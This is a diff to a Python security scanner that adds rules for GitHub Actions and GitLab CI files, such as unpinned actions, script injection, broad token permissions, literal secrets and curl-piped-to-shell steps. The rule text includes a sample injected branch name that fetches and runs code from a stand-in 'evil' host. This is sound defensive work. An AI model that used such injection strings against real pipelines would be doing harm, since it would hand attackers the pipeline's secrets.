@@ -2,10 +2,12 @@
 
 Compose files, Dockerfiles, Kubernetes manifests and Terraform decide whether a tool ends up
 reachable from the internet, running as root, with a published database port and a literal
-password. This scanner reads them offline with its own rules: YAML through PyYAML's node
-tree (for line numbers), Dockerfiles and HCL by line scanning. No network call, no external
-binary. One finding per rule, its evidence capped at `max_evidence`; every excerpt and note
-is redacted, and a secret's value never leaves the scanner.
+password; its CI pipelines (GitHub Actions workflows and `.gitlab-ci.yml`, UNVAR-137) decide
+what runs with its deployment credentials. This scanner reads them offline with its own
+rules: YAML through PyYAML's node tree (for line numbers), Dockerfiles and HCL by line
+scanning. No network call, no external binary. One finding per rule, its evidence capped at
+`max_evidence`; every excerpt and note is redacted, and a secret's value never leaves the
+scanner.
 
 The rules are data (`RULES`): severity, category, title and wording per rule, effort bands in
 `effort.EFFORT_RULES`. A per-rule reference such as a CWE id is one more `Rule` field.
@@ -30,19 +32,32 @@ from unvarnish.config import DEFAULT_SCANNER_OPTIONS
 from unvarnish.render.markdown import code_span
 from unvarnish.scanners.base import ScanContext
 from unvarnish.scanners.effort import rule_effort
-from unvarnish.scanners.secrets import fingerprint, redact_text, tree_skip_reason
+from unvarnish.scanners.pipelines import (
+    PRIVILEGED_TRIGGERS,
+    deploy_action,
+    deploy_command,
+    names_pr_head,
+    pipes_to_shell,
+    run_checks_out_pr,
+    unpinned_action,
+    untrusted_contexts,
+)
+from unvarnish.scanners.secrets import fingerprint, redact_text, scan_text, tree_skip_reason
 from unvarnish.schemas.finding import Category, Evidence, Finding, Severity, Source
 from unvarnish.schemas.inventory import Census
 from unvarnish.util.plural import plural
 
 NAME = "deployment_exposure"
-FAMILIES = ("compose", "dockerfile", "kubernetes", "terraform")
+FAMILIES = ("compose", "dockerfile", "kubernetes", "terraform", "github_actions", "gitlab_ci")
+PIPELINE_FAMILIES = ("github_actions", "gitlab_ci")  # CI pipelines (UNVAR-137)
 # How the documents name each family's files: (singular, plural).
 FAMILY_NOUNS: dict[str, tuple[str, str]] = {
     "compose": ("Compose file", "Compose files"),
     "dockerfile": ("Dockerfile", "Dockerfiles"),
     "kubernetes": ("Kubernetes manifest", "Kubernetes manifests"),
     "terraform": ("Terraform file", "Terraform files"),
+    "github_actions": ("GitHub Actions workflow", "GitHub Actions workflows"),
+    "gitlab_ci": ("GitLab CI file", "GitLab CI files"),
 }
 MAX_EXCERPT = 200
 # A line is cut to this before the masking regexes run, after every known raw value is
@@ -239,6 +254,71 @@ RULES: dict[str, Rule] = {r.id: r for r in (
          "without credentials.",
          "Make the storage private, keep the public access block on, and serve public files "
          "through signed URLs or a CDN."),
+    # CI pipelines (UNVAR-137).
+    Rule("gha_unpinned_action", "github_actions", _S.medium, _C.security,
+         "Action not pinned to a commit SHA",
+         "A GitHub Actions workflow uses an action, reusable workflow or Docker image by a "
+         "tag or branch instead of a full commit SHA or image digest",
+         "Whoever controls the action's repository, its owner or an attacker who takes it "
+         "over, can move the tag to new code, which then runs with the workflow's token and "
+         "secrets on its next run.",
+         "Pin each `uses:` to a full commit SHA (with the version in a comment), and let "
+         "Dependabot or Renovate propose updates."),
+    Rule("gha_untrusted_checkout", "github_actions", _S.high, _C.security,
+         "Pull request code checked out in a privileged workflow",
+         "A workflow triggered by `pull_request_target` or `workflow_run` checks out the pull "
+         "request's or the triggering run's code",
+         "These triggers run with the repository's secrets and a write token; building or "
+         "running code from a fork's pull request hands both to anyone who opens one.",
+         "Check out the base branch only, or move the build to a `pull_request` workflow and "
+         "pass results to the privileged one as artifacts it treats as data."),
+    Rule("gha_script_injection", "github_actions", _S.high, _C.security,
+         "Untrusted input expanded in a workflow script",
+         "A workflow expands an attacker-controlled value (`${{ github.event.* }}`, "
+         "`github.head_ref`) directly inside a `run:` script",
+         "The value is pasted into the script before the shell runs it: a pull request title "
+         "or branch name such as `a\"; curl evil | sh; #` runs commands with the job's token "
+         "and secrets.",
+         "Pass the value through an environment variable (`env: TITLE: ${{ ... }}`) and use "
+         "`\"$TITLE\"` in the script."),
+    Rule("gha_token_permissions", "github_actions", _S.medium, _C.security,
+         "Workflow token with broad or default permissions",
+         "A workflow sets `permissions: write-all`, or deploys or publishes with no "
+         "`permissions` block at workflow or job level",
+         "The job's `GITHUB_TOKEN` can write to the repository, its releases and packages: a "
+         "compromised step or action can push code or publish a release. Without a block the "
+         "token gets the repository's default, read and write on older repositories.",
+         "Declare least-privilege `permissions` per job (`contents: read` by default), and "
+         "grant `write` or `id-token: write` only to the job that deploys."),
+    Rule("gha_secret_literal", "github_actions", _S.high, _C.security,
+         "Literal secret in a workflow",
+         "A GitHub Actions workflow sets a credential to a literal value in `env:`",
+         "Anyone who can read the repository holds the credential, and its history keeps it "
+         "after the line is removed.",
+         "Rotate the credential, store it as an Actions secret and read it with "
+         "`${{ secrets.NAME }}`."),
+    Rule("gitlab_unpinned_image", "gitlab_ci", _S.low, _C.dependency,
+         "CI image pinned to latest or untagged",
+         "A GitLab CI job or service image is tagged `latest` or has no tag",
+         "The pipeline runs whatever the image is that day: builds are not reproducible, and "
+         "a bad or compromised push runs with the pipeline's variables on its next run.",
+         "Pin each image to a version tag, or better a digest (`image@sha256:...`)."),
+    Rule("gitlab_secret_literal", "gitlab_ci", _S.high, _C.security,
+         "Literal secret in GitLab CI variables",
+         "A `.gitlab-ci.yml` sets a credential to a literal value in `variables:`",
+         "Anyone who can read the repository holds the credential, and its history keeps it "
+         "after the line is removed.",
+         "Rotate the credential and store it as a masked, protected CI/CD variable in the "
+         "project's settings."),
+    Rule("gitlab_curl_pipe_shell", "gitlab_ci", _S.medium, _C.security,
+         "Downloaded script piped to a shell",
+         "A GitLab CI script runs what `curl` or `wget` downloads (`curl ... | sh`, "
+         "`bash <(curl ...)`)",
+         "The pipeline runs whatever the server returns that day, unverified, with the job's "
+         "variables and deploy credentials: a compromised or changed download runs in CI "
+         "unnoticed.",
+         "Download to a file, verify its checksum or signature, then run it; or use a pinned "
+         "package or image that ships the tool."),
 )}
 
 
@@ -258,8 +338,13 @@ SKIPPED_CLASSES = {Classification.binary, Classification.vendored, Classificatio
 def family_of(path: str) -> str | None:
     """The family a file's name puts it in; YAML that is not Compose is a Kubernetes
     candidate, judged by its content."""
-    name = PurePosixPath(path).name
+    pure = PurePosixPath(path)
+    name = pure.name
     low = name.lower()
+    if low == ".gitlab-ci.yml" or low.endswith((".gitlab-ci.yml", ".gitlab-ci.yaml")):
+        return "gitlab_ci"
+    if pure.parent.parts[-2:] == (".github", "workflows") and low.endswith((".yml", ".yaml")):
+        return "github_actions"
     if COMPOSE_NAME_RE.match(low):
         return "compose"
     if low.endswith(".dockerignore"):
@@ -682,10 +767,13 @@ class DeploymentExposureScanner:
     def __init__(self) -> None:
         self.notes: list[str] = []
         self.coverage: dict[str, int] = {}
+        # The paths read per family, for architecture.md to name the pipelines (UNVAR-137).
+        self.coverage_files: dict[str, list[str]] = {}
 
     def run(self, ctx: ScanContext) -> list[Finding]:
         self.notes = []
         self.coverage = {}
+        self.coverage_files = {}
         ignored = [str(r) for r in (_option(ctx, "ignore_rules") or [])]
         unknown = [r for r in ignored if r not in RULES]
         if unknown:
@@ -721,6 +809,7 @@ class DeploymentExposureScanner:
                     _budget.reset(token)
                 if ok:
                     checked += 1
+                    self.coverage_files.setdefault(family, []).append(path)
                 else:
                     unparsable.append(path)
             self.coverage[family] = checked
@@ -1122,6 +1211,194 @@ class DeploymentExposureScanner:
             for key in ("allow_nested_items_to_be_public", "allow_blob_public_access"):
                 if attr(key) == "true":
                     flag("tf_public_storage", block.attrs[key][1])
+
+    # --- CI pipelines (UNVAR-137) ----------------------------------------------------------
+
+    def _github_actions(self, path: str, text: str, lines: list[str]) -> bool:
+        docs = load_yaml(text)
+        if docs is None:
+            return False
+        for doc in docs:
+            if isinstance(doc, yaml.MappingNode):
+                self._workflow(path, lines, doc)
+        return True
+
+    def _workflow(self, path: str, lines: list[str], doc: yaml.Node) -> None:
+        triggers = _triggers(get(doc, "on"))
+        privileged = [t for t in PRIVILEGED_TRIGGERS if t in triggers]
+        top = get(doc, "permissions")
+        self._write_all(path, lines, top, "workflow")
+        self._literal_env("gha_secret_literal", path, lines, get(doc, "env"), "workflow `env`")
+        for job_id, job in items(get(doc, "jobs")):
+            if not isinstance(job, yaml.MappingNode):
+                continue
+            label = f"job {code_span(job_id)}"
+            uses = get(job, "uses")  # a reusable workflow
+            if unpinned_action(scalar(uses) or ""):
+                self._hit("gha_unpinned_action", path, *_at(lines, uses),
+                          f"{label}: {code_span((scalar(uses) or '').strip())}")
+            own = get(job, "permissions")
+            self._write_all(path, lines, own, label)
+            self._literal_env("gha_secret_literal", path, lines, get(job, "env"),
+                              f"{label} `env`")
+            for step in seq(get(job, "steps")):
+                if isinstance(step, yaml.MappingNode):
+                    self._step(path, lines, step, label, privileged,
+                               open_token=top is None and own is None)
+
+    def _step(self, path: str, lines: list[str], step: yaml.Node, label: str,
+              privileged: list[str], open_token: bool) -> None:
+        uses_node, run_node = get(step, "uses"), get(step, "run")
+        uses, run = (scalar(uses_node) or "").strip(), scalar(run_node)
+        if unpinned_action(uses):
+            self._hit("gha_unpinned_action", path, *_at(lines, uses_node),
+                      f"{label}: {code_span(uses)}")
+        self._literal_env("gha_secret_literal", path, lines, get(step, "env"),
+                          f"{label}, step `env`")
+        if privileged:
+            trigger = " and ".join(code_span(t) for t in privileged)
+            if uses.lower().startswith("actions/checkout@"):
+                for key in ("ref", "repository"):
+                    node = get(step, "with", key)
+                    if names_pr_head(scalar(node) or ""):
+                        self._hit("gha_untrusted_checkout", path, *_at(lines, node),
+                                  f"{label}: a {trigger} workflow checks out "
+                                  f"{code_span((scalar(node) or '').strip())}")
+            for n in self._located(lines, run_node, run_checks_out_pr):
+                self._hit("gha_untrusted_checkout", path, n, _text(lines, n),
+                          f"{label}: a {trigger} workflow fetches the pull request's code in "
+                          "`run`")
+        for n in self._located(lines, run_node, lambda t: bool(untrusted_contexts(t))):
+            found = untrusted_contexts(_text(lines, n)) or untrusted_contexts(run or "")
+            self._hit("gha_script_injection", path, n, _text(lines, n),
+                      f"{label}: " + ", ".join(code_span(c) for c in found[:NOTE_EXAMPLES])
+                      + " in `run`")
+        if not open_token:
+            return
+        why = " with no `permissions` block, so its token has the repository's default"
+        if deploy_action(uses):
+            self._hit("gha_token_permissions", path, *_at(lines, uses_node),
+                      f"{label} deploys or publishes ({code_span(uses)}){why}")
+        for n in self._located(lines, run_node, lambda t: deploy_command(t) is not None):
+            what = deploy_command(_text(lines, n)) or deploy_command(run or "")
+            self._hit("gha_token_permissions", path, n, _text(lines, n),
+                      f"{label} deploys or publishes ({code_span(what)}){why}")
+
+    def _write_all(self, path: str, lines: list[str], node: yaml.Node | None,
+                   where: str) -> None:
+        if (scalar(node) or "").strip().lower() == "write-all":
+            self._hit("gha_token_permissions", path, *_at(lines, node),
+                      f"{where}: `permissions: write-all`")
+
+    def _literal_env(self, rule: str, path: str, lines: list[str], node: yaml.Node | None,
+                     where: str) -> None:
+        """Each credential the secrets scanner's rules find in an `env:` or `variables:`
+        value (a GitLab variable may be `{value: ..., description: ...}`), cut after its key
+        and identified by fingerprint."""
+        for knode, vnode in keyed(node):
+            value = scalar(get(vnode, "value") if isinstance(vnode, yaml.MappingNode)
+                           else vnode)
+            if not value or not value.strip():
+                continue
+            n = line_of(knode)
+            for raw in literal_secrets(path, knode.value, value):
+                self._hit(rule, path, n, _text(lines, n), f"{where}, {code_span(knode.value)}",
+                          raw=raw, key=knode.value, start=knode.start_mark.column)
+
+    def _gitlab_ci(self, path: str, text: str, lines: list[str]) -> bool:
+        docs = load_yaml(text)
+        if docs is None:
+            return False
+        for doc in docs:
+            if not isinstance(doc, yaml.MappingNode):
+                continue
+            self._gitlab_job(path, lines, doc, "global")
+            self._gitlab_job(path, lines, get(doc, "default"), "`default`")
+            for name, job in items(doc):
+                if name not in GITLAB_KEYWORDS:
+                    self._gitlab_job(path, lines, job, f"job {code_span(name)}")
+        return True
+
+    def _gitlab_job(self, path: str, lines: list[str], job: yaml.Node | None,
+                    label: str) -> None:
+        if not isinstance(job, yaml.MappingNode):
+            return
+        for node in [get(job, "image"), *seq(get(job, "services"))]:
+            named = get(node, "name") if isinstance(node, yaml.MappingNode) else node
+            image = scalar(named)
+            tag = _floating_tag(image or "")
+            if named is not None and tag:
+                self._hit("gitlab_unpinned_image", path, *_at(lines, named),
+                          f"{label}: {code_span((image or '').strip())}, {tag}")
+        self._literal_env("gitlab_secret_literal", path, lines, get(job, "variables"),
+                          f"{label} `variables`")
+        for key in ("before_script", "script", "after_script"):
+            for item in _flatten(get(job, key)):
+                for n in self._located(lines, item, _pipes_to_shell):
+                    self._hit("gitlab_curl_pipe_shell", path, n, _text(lines, n),
+                              f"{label}, `{key}`")
+
+    @staticmethod
+    def _located(lines: list[str], node: yaml.Node | None,
+                 test: Callable[[str], bool]) -> list[int]:
+        """The lines of a scalar's source where `test` holds, read raw so the excerpt is the
+        line judged; its first line when only the parsed value passes (escapes or folding
+        that split the text differently)."""
+        if not isinstance(node, yaml.ScalarNode):
+            return []
+        first, last = node.start_mark.line, node.end_mark.line
+        if node.end_mark.column == 0 and last > first:
+            last -= 1  # a block scalar ends at the start of the next line
+        out = [i + 1 for i in range(first, min(last, len(lines) - 1) + 1) if test(lines[i])]
+        if not out and test(node.value):
+            out = [first + 1]
+        return out
+
+
+# Top-level `.gitlab-ci.yml` keys that are not jobs.
+GITLAB_KEYWORDS = {"image", "services", "stages", "types", "before_script", "after_script",
+                   "variables", "cache", "default", "include", "workflow", "spec"}
+
+
+def _text(lines: list[str], n: int) -> str:
+    return lines[n - 1] if 0 < n <= len(lines) else ""
+
+
+def _at(lines: list[str], node: yaml.Node) -> tuple[int, str]:
+    n = line_of(node)
+    return n, _text(lines, n)
+
+
+def _triggers(node: yaml.Node | None) -> set[str]:
+    """A workflow's `on:` events: one name, a list of names or a mapping of them."""
+    if isinstance(node, yaml.ScalarNode):
+        return {node.value.strip()}
+    if isinstance(node, yaml.SequenceNode):
+        return {(scalar(n) or "").strip() for n in seq(node)}
+    return {k for k, _ in items(node)}
+
+
+def _flatten(node: yaml.Node | None, depth: int = 0) -> list[yaml.Node]:
+    """A script's lines: one string or a list, nested lists (`!reference`) flattened."""
+    if isinstance(node, yaml.ScalarNode):
+        return [node]
+    if depth > 4:
+        return []
+    return [leaf for n in seq(node) for leaf in _flatten(n, depth + 1)]
+
+
+def _pipes_to_shell(text: str) -> bool:
+    return any(pipes_to_shell(line) for line in text.split("\n"))
+
+
+def literal_secrets(path: str, key: str, value: str) -> list[str]:
+    """The credentials the secrets scanner's rules find in an `env:` or `variables:` entry,
+    read as the line `key: value` (and, for a value with spaces, `key: "value"`): the same
+    detection, placeholders such as `${{ secrets.X }}` and `$CI_JOB_TOKEN` included."""
+    found = [m.raw for m in scan_text(path, f"{key}: {value}")]
+    if not found and '"' not in value and "\n" not in value:
+        found = [m.raw for m in scan_text(path, f'{key}: "{value}"')]
+    return list(dict.fromkeys(found))
 
 
 PRINCIPAL_ANY_RE = re.compile(
